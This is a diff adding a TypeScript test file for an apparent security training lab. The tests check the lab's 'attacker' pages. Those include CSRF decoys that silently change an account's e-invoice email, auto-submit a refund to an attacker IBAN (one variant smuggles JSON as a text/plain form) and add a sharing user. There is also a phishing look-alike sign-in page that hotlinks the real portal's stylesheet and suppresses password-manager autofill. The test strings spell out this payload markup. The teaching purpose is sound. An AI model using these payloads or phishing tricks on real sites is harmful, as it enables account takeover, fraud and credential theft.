@@ -1,0 +1,81 @@
+import { test } from "node:test";
+import assert from "node:assert/strict";
+import { readFileSync, readdirSync } from "node:fs";
+
+// The attacker's pages (attacker/pages, served by attacker/collector.py on 8091): the CSRF decoys
+// and the phishing look-alike the A01 lessons use.
+
+const pages = new URL("../../attacker/pages/", import.meta.url);
+const read = (name: string) => readFileSync(new URL(name, pages), "utf8");
+const lessonPages = readdirSync(pages).filter((f) => /^(csrf|phish)-.*\.html$/.test(f));
+
+test("frame.js is the shop's frame.js, byte for byte", () => {
+  assert.equal(read("frame.js"), readFileSync(new URL("../../targets/shop/src/public/frame.js", import.meta.url), "utf8"));
+});
+
+test("every page the collector serves exists", () => {
+  for (const name of [
+    "csrf-einvoice.html",
+    "csrf-einvoice-quiet.html",
+    "csrf-refund.html",
+    "csrf-refund-json.html",
+    "csrf-sharing.html",
+    "csrf-sharing-notoken.html",
+    "phish-portal.html",
+  ]) {
+    assert.ok(lessonPages.includes(name), name);
+  }
+});
+
+test("every csrf and phish page targets {{portal}}, reports to the presenter and has no inline script", () => {
+  for (const name of lessonPages) {
+    const page = read(name);
+    assert.match(page, /\{\{portal\}\}/, `${name} uses {{portal}}`);
+    assert.match(page, /<html lang="en" data-presenter-origin="\{\{presenter\}\}">/, `${name} presenter origin`);
+    assert.match(page, /<script src="\/pages\/frame\.js" defer><\/script>/, `${name} loads frame.js`);
+    for (const tag of page.match(/<script\b[^>]*>/gi) ?? []) assert.match(tag, /\bsrc=/, `${name}: ${tag}`);
+    assert.doesNotMatch(page, /\son[a-z]+=/i, `${name} has no inline event handler`);
+    assert.doesNotMatch(page, /\bstyle=/i, `${name} has no inline style`);
+    // Only the known placeholders (the collector replaces exactly these).
+    for (const m of page.matchAll(/\{\{(\w+)\}\}/g)) assert.ok(["portal", "portal_origin", "presenter", "mode"].includes(m[1]!), `${name}: {{${m[1]}}}`);
+  }
+});
+
+test("the CSRF decoys carry their exact request", () => {
+  const img = '<img src="{{portal}}/account/einvoice?email=billing@nordvik-outlet.example" width="1" height="1" alt="">';
+  assert.ok(read("csrf-einvoice.html").includes(img));
+  assert.ok(read("csrf-einvoice-quiet.html").includes(img.replace(' alt="">', ' alt="" referrerpolicy="no-referrer">')));
+  const refund = read("csrf-refund.html");
+  assert.ok(refund.includes('<iframe name="sink" hidden></iframe><form data-autosubmit method="post" action="{{portal}}/account/refund" target="sink"><input type="hidden" name="iban" value="SE00 9999 8888 7777 6666 5555"></form>'));
+  const json = read("csrf-refund-json.html");
+  assert.ok(json.includes('<form data-autosubmit method="post" action="{{portal}}/account/refund" target="sink" enctype="text/plain">'));
+  assert.ok(json.includes(`<input type="hidden" name='{"iban":"SE00 9999 8888 7777 6666 5555","pad":"' value='"}'>`));
+  const sharing = read("csrf-sharing.html");
+  assert.match(sharing, /action="\{\{portal\}\}\/account\/sharing"/);
+  assert.match(sharing, /name="username" value="anna\.berg"/);
+  assert.match(sharing, /name="csrf" value="[0-9a-f]{64}"/);
+  const notoken = read("csrf-sharing-notoken.html");
+  assert.match(notoken, /action="\{\{portal\}\}\/account\/sharing"/);
+  assert.match(notoken, /name="username" value="anna\.berg"/);
+  assert.doesNotMatch(notoken, /name="csrf"/);
+  for (const name of lessonPages.filter((n) => n.startsWith("csrf-"))) {
+    const page = read(name);
+    assert.match(page, /Nordvik Outlet: winter sale, up to 60 % off/, `${name} decoy`);
+    assert.match(page, /Thanks for visiting!/, `${name} thanks`);
+    assert.doesNotMatch(page, /<a\b/i, `${name} has no links`);
+  }
+});
+
+test("the phishing page looks like the portal's sign-in and posts to itself", () => {
+  const page = read("phish-portal.html");
+  // Hotlinked from the real portal, as phishing kits do.
+  assert.match(page, /<link rel="stylesheet" href="\{\{portal_origin\}\}\/static\/nordvik\.css">/);
+  assert.match(page, /Your session timed out for security reasons\. Please sign in again\./);
+  assert.match(page, /<form method="post" action="\{\{mode\}\}"[^>]* autocomplete="off">/, "posts to itself");
+  const quiet = 'autocomplete="off" autocapitalize="none" spellcheck="false" data-1p-ignore data-bwignore data-lpignore="true" data-form-type="other"';
+  assert.ok(page.includes(`<input name="customer" ${quiet} required>`), "customer field is QUIET");
+  assert.ok(page.includes(`<input name="secret" type="text" class="masked" ${quiet} required>`), "secret field is QUIET and masked");
+  assert.doesNotMatch(page, /type="password"/);
+  // The {{portal}} base is where the look-alike's links point (the real portal's mode).
+  assert.match(page, /href="\{\{portal\}\}\/"/);
+});
